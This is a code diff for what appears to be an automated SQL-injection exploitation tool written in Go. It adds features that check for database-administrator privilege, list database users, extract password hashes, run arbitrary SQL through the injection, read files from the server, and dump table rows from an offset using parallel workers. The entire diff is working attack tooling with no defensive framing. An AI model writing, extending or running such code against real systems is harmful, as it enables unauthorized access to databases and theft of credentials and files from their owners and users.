@@ -127,20 +127,33 @@ type Actions struct {
 	Tables      bool
 	Columns     bool
 	Dump        bool
+	Users       bool
+	Passwords   bool
+	IsDBA       bool
+	SQLQuery    string
+	FileRead    string
 	DB          string
 	Table       string
 	Cols        []string
+	Start       int
 	Limit       int
 }
 
 type Result struct {
-	Info      *Info    `json:"info,omitempty"`
-	Databases []string `json:"databases,omitempty"`
-	Database  string   `json:"database,omitempty"`
-	Tables    []string `json:"tables,omitempty"`
-	Columns   []Column `json:"columns,omitempty"`
-	Dump      *Table   `json:"dump,omitempty"`
-	Errors    []string `json:"errors,omitempty"`
+	Info       *Info    `json:"info,omitempty"`
+	DBA        string   `json:"dba,omitempty"`
+	Databases  []string `json:"databases,omitempty"`
+	Database   string   `json:"database,omitempty"`
+	Tables     []string `json:"tables,omitempty"`
+	Columns    []Column `json:"columns,omitempty"`
+	Dump       *Table   `json:"dump,omitempty"`
+	Users      []string `json:"users,omitempty"`
+	Passwords  []string `json:"passwords,omitempty"`
+	Query      string   `json:"query,omitempty"`
+	QueryValue string   `json:"query_value,omitempty"`
+	File       string   `json:"file,omitempty"`
+	FileData   string   `json:"file_data,omitempty"`
+	Errors     []string `json:"errors,omitempty"`
 }
 
 func (s *Session) resolveDB(given string) string {
@@ -179,10 +192,25 @@ func (s *Session) Run(actions Actions) Result {
 		}
 		result.Info = &info
 	}
+	if actions.IsDBA {
+		result.DBA = s.DBA()
+	}
 	if actions.Databases {
 		result.Databases = s.Databases()
 		if len(result.Databases) == 0 {
 			result.Errors = append(result.Errors, "no databases enumerated")
+		}
+	}
+	if actions.Users {
+		result.Users = s.UsersList()
+		if len(result.Users) == 0 {
+			result.Errors = append(result.Errors, "no database users enumerated")
+		}
+	}
+	if actions.Passwords {
+		result.Passwords = s.PasswordsList()
+		if len(result.Passwords) == 0 {
+			result.Errors = append(result.Errors, "no password hashes enumerated")
 		}
 	}
 	if actions.Tables {
@@ -211,7 +239,7 @@ func (s *Session) Run(actions Actions) Result {
 		if actions.Table == "" {
 			result.Errors = append(result.Errors, "dump requires a table (-T)")
 		} else {
-			table, err := s.DumpTable(db, actions.Table, actions.Cols, actions.Limit)
+			table, err := s.DumpTable(db, actions.Table, actions.Cols, actions.Start, actions.Limit)
 			if err != nil {
 				result.Errors = append(result.Errors, err.Error())
 			} else {
@@ -219,7 +247,71 @@ func (s *Session) Run(actions Actions) Result {
 			}
 		}
 	}
+	if actions.SQLQuery != "" {
+		result.Query = actions.SQLQuery
+		if value, ok := s.Fetch(actions.SQLQuery); ok {
+			result.QueryValue = clean(value)
+		} else {
+			result.Errors = append(result.Errors, "query returned no value")
+		}
+	}
+	if actions.FileRead != "" {
+		result.File = actions.FileRead
+		if value, ok := s.FileRead(actions.FileRead); ok {
+			result.FileData = value
+		} else {
+			result.Errors = append(result.Errors, "file could not be read (missing privilege or unsupported engine)")
+		}
+	}
 	return result
+}
+
+func (s *Session) DBA() string {
+	if s.dialect.IsDBA == "" {
+		return "unknown"
+	}
+	value, ok := s.Fetch(s.dialect.IsDBA)
+	if !ok {
+		return "no"
+	}
+	value = strings.ToLower(clean(value))
+	switch {
+	case strings.Contains(value, "true") || value == "1":
+		return "yes"
+	case strings.Contains(value, "false") || value == "0":
+		return "no"
+	default:
+		return "unknown"
+	}
+}
+
+func (s *Session) UsersList() []string {
+	if s.dialect.Users == nil {
+		return nil
+	}
+	value, ok := s.Fetch(s.dialect.Users())
+	if !ok {
+		return nil
+	}
+	return lines(value)
+}
+
+func (s *Session) PasswordsList() []string {
+	if s.dialect.Passwords == nil {
+		return nil
+	}
+	value, ok := s.Fetch(s.dialect.Passwords())
+	if !ok {
+		return nil
+	}
+	return lines(value)
+}
+
+func (s *Session) FileRead(path string) (string, bool) {
+	if s.dialect.ReadFile == nil {
+		return "", false
+	}
+	return s.Fetch(s.dialect.ReadFile(path))
 }
 
 func (s *Session) Engine() string {
@@ -313,7 +405,7 @@ func (s *Session) Count(db, table string) int {
 	return number
 }
 
-func (s *Session) DumpTable(db, table string, columns []string, limit int) (Table, error) {
+func (s *Session) DumpTable(db, table string, columns []string, start, limit int) (Table, error) {
 	result := Table{Database: db, Name: table}
 	if len(columns) == 0 {
 		for _, column := range s.Columns(db, table) {
@@ -329,11 +421,18 @@ func (s *Session) DumpTable(db, table string, columns []string, limit int) (Tabl
 		return result, errors.New("row count could not be read")
 	}
 	result.Count = total
-	if limit > 0 && limit < total {
-		total = limit
+	if start < 0 {
+		start = 0
+	}
+	want := total - start
+	if limit > 0 && limit < want {
+		want = limit
+	}
+	if want < 0 {
+		want = 0
 	}
 
-	rows := make([][]string, total)
+	rows := make([][]string, want)
 	if s.strategy == stratUnion || s.strategy == stratError {
 		workers := s.workers
 		if workers < 1 {
@@ -341,19 +440,19 @@ func (s *Session) DumpTable(db, table string, columns []string, limit int) (Tabl
 		}
 		semaphore := make(chan struct{}, workers)
 		var group sync.WaitGroup
-		for offset := 0; offset < total; offset++ {
+		for index := 0; index < want; index++ {
 			group.Add(1)
 			semaphore <- struct{}{}
-			go func(index int) {
+			go func(position int) {
 				defer group.Done()
 				defer func() { <-semaphore }()
-				rows[index] = s.row(db, table, columns, index)
-			}(offset)
+				rows[position] = s.row(db, table, columns, start+position)
+			}(index)
 		}
 		group.Wait()
 	} else {
-		for offset := 0; offset < total; offset++ {
-			rows[offset] = s.row(db, table, columns, offset)
+		for index := 0; index < want; index++ {
+			rows[index] = s.row(db, table, columns, start+index)
 		}
 	}
 	result.Rows = rows
